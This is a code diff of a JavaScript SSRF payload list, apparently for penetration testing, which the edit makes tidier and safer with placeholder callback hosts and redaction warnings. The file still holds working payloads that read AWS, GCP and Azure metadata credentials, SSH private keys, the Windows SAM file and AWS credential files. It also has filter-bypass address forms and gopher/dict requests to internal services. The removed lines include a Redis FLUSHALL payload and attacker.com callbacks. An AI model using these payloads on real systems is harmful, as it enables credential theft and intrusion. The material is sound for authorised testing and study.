@@ -1,5 +1,7 @@
-// SSRF (Server-Side Request Forgery) Payload Generator - Educational Penetration Testing Tool
-// WARNING: For authorized testing and educational purposes only
+// SSRF payloads. Out-of-band ones call back to the tester's own {CALLBACK_HOST}.
+
+const LIVE_CREDENTIALS = 'Can return working credentials. Stop at proof that they are readable, do not use them, and redact them in your notes.'
+const SECRET_FILE = 'Can return private keys or password hashes. Stop at proof that the file is readable and redact it in your notes.'
 
 const ssrfPayloads = {
   cloudMetadata: {
@@ -9,10 +11,12 @@ const ssrfPayloads = {
     payloads: [
       {
         name: 'AWS IMDSv1 - Credentials',
+        warning: LIVE_CREDENTIALS,
         code: 'http://169.254.169.254/latest/meta-data/iam/security-credentials/'
       },
       {
         name: 'AWS IMDSv1 - User Data',
+        warning: LIVE_CREDENTIALS,
         code: 'http://169.254.169.254/latest/user-data'
       },
       {
@@ -25,23 +29,25 @@ const ssrfPayloads = {
       },
       {
         name: 'AWS IMDSv2 - Use Token (Step 2)',
-        code: 'http://169.254.169.254/latest/meta-data/\n[Use header: X-aws-ec2-metadata-token: <TOKEN>]'
+        code: 'http://169.254.169.254/latest/meta-data/\nX-aws-ec2-metadata-token: {TOKEN_FROM_STEP_1}'
       },
       {
         name: 'GCP Metadata - Service Account Token',
-        code: 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token\n[Use header: Metadata-Flavor: Google]'
+        warning: LIVE_CREDENTIALS,
+        code: 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token\nMetadata-Flavor: Google'
       },
       {
         name: 'GCP Metadata - Project ID',
-        code: 'http://metadata.google.internal/computeMetadata/v1/project/project-id\n[Use header: Metadata-Flavor: Google]'
+        code: 'http://metadata.google.internal/computeMetadata/v1/project/project-id\nMetadata-Flavor: Google'
       },
       {
         name: 'Azure Instance Metadata',
-        code: 'http://169.254.169.254/metadata/instance?api-version=2021-02-01\n[Use header: Metadata: true]'
+        code: 'http://169.254.169.254/metadata/instance?api-version=2021-02-01\nMetadata: true'
       },
       {
         name: 'Azure - Managed Identity Token',
-        code: 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/\n[Use header: Metadata: true]'
+        warning: LIVE_CREDENTIALS,
+        code: 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/\nMetadata: true'
       }
     ]
   },
@@ -52,7 +58,7 @@ const ssrfPayloads = {
     payloads: [
       {
         name: 'Redis - Info',
-        code: 'http://127.0.0.1:6379/\n[Note: Use Gopher protocol for full Redis interaction]'
+        code: 'http://127.0.0.1:6379/'
       },
       {
         name: 'Elasticsearch - Cluster Info',
@@ -107,6 +113,7 @@ const ssrfPayloads = {
       },
       {
         name: '/proc/self/environ (Linux)',
+        warning: LIVE_CREDENTIALS,
         code: 'file:///proc/self/environ'
       },
       {
@@ -119,14 +126,17 @@ const ssrfPayloads = {
       },
       {
         name: 'Windows SAM database',
+        warning: SECRET_FILE,
         code: 'file:///C:/Windows/System32/config/SAM'
       },
       {
         name: 'AWS credentials',
+        warning: LIVE_CREDENTIALS,
         code: 'file:///home/ubuntu/.aws/credentials'
       },
       {
         name: 'SSH private key',
+        warning: SECRET_FILE,
         code: 'file:///root/.ssh/id_rsa'
       }
     ]
@@ -161,15 +171,23 @@ const ssrfPayloads = {
         code: 'http://0x7f.0.0.1/'
       },
       {
-        name: 'DNS rebinding domain (example)',
-        code: 'http://spoofed.attacker.com/  [Setup DNS to resolve to 127.0.0.1]'
+        name: 'Your own name pointed at 127.0.0.1 in DNS',
+        code: 'http://internal.{CALLBACK_HOST}/'
       },
       {
-        name: 'URL with credentials (bypass)',
-        code: 'http://expected.com@127.0.0.1/'
+        name: 'Trusted name placed before the @',
+        code: 'http://trusted.example@127.0.0.1/'
       },
       {
-        name: 'Double URL-encoded',
+        name: 'Short form of 127.0.0.1',
+        code: 'http://127.1/'
+      },
+      {
+        name: 'All interfaces address',
+        code: 'http://0.0.0.0/'
+      },
+      {
+        name: 'URL-encoded address',
         code: 'http://%31%32%37%2e%30%2e%30%2e%31/'
       }
     ]
@@ -180,24 +198,24 @@ const ssrfPayloads = {
     category: 'Protocols',
     payloads: [
       {
-        name: 'Gopher - Redis FLUSHALL',
-        code: 'gopher://127.0.0.1:6379/_FLUSH%20ALL%0D%0A'
+        name: 'Gopher - Redis INFO (read only)',
+        code: 'gopher://127.0.0.1:6379/_INFO%0D%0A'
       },
       {
         name: 'Gopher - HTTP request',
         code: 'gopher://127.0.0.1:80/_GET%20/%20HTTP/1.1%0D%0AHost%3A%20localhost%0D%0A%0D%0A'
       },
       {
-        name: 'DICT - Server info',
-        code: 'dict://127.0.0.1:11211/stat'
+        name: 'DICT - Memcached stats',
+        code: 'dict://127.0.0.1:11211/stats'
       },
       {
-        name: 'LDAP - Null base query',
-        code: 'ldap://127.0.0.1:389/%0a'
+        name: 'LDAP - Local directory',
+        code: 'ldap://127.0.0.1:389/'
       },
       {
-        name: 'FTP - Bounce scan',
-        code: 'ftp://attacker.com:21/'
+        name: 'FTP - Call back',
+        code: 'ftp://{CALLBACK_HOST}:21/'
       },
       {
         name: 'SFTP - Internal host',
@@ -211,16 +229,16 @@ const ssrfPayloads = {
     category: 'DNS / OOB',
     payloads: [
       {
-        name: 'Basic DNS lookup (Burp Collaborator)',
+        name: 'HTTP request, with its DNS lookup',
         code: 'http://{CALLBACK_HOST}/'
       },
       {
-        name: 'DNS rebinding with subdomain',
+        name: 'Internal address as a subdomain (weak allowlists)',
         code: 'http://169.254.169.254.{CALLBACK_HOST}/'
       },
       {
-        name: 'HTTP via DNS OOB',
-        code: 'http://{CALLBACK_HOST}/path?data=exfil'
+        name: 'Path that marks which input called back',
+        code: 'http://{CALLBACK_HOST}/ssrf-probe?input=url'
       },
       {
         name: 'HTTPS OOB',
